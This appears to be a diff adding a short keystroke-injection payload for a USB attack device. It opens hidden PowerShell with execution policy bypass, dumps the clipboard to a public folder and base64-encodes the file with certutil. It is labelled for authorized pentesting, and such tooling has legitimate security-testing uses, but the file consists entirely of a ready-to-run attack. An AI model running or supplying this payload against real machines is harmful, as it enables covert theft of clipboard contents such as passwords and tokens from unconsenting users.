@@ -1,0 +1,20 @@
+REM Clipboard dump via PowerShell + certutil
+REM For authorized pentesting only
+DEFAULTDELAY 80
+
+GUI r
+DELAY 500
+STRING powershell -w hidden -ep bypass
+ENTER
+DELAY 1200
+
+INPUT Target PowerShell open? Press to continue.
+
+STRING Get-Clipboard | Out-File C:\Users\Public\cb.txt
+ENTER
+DELAY 300
+STRING certutil -encode C:\Users\Public\cb.txt C:\Users\Public\cb.b64
+ENTER
+DELAY 500
+STRING exit
+ENTER
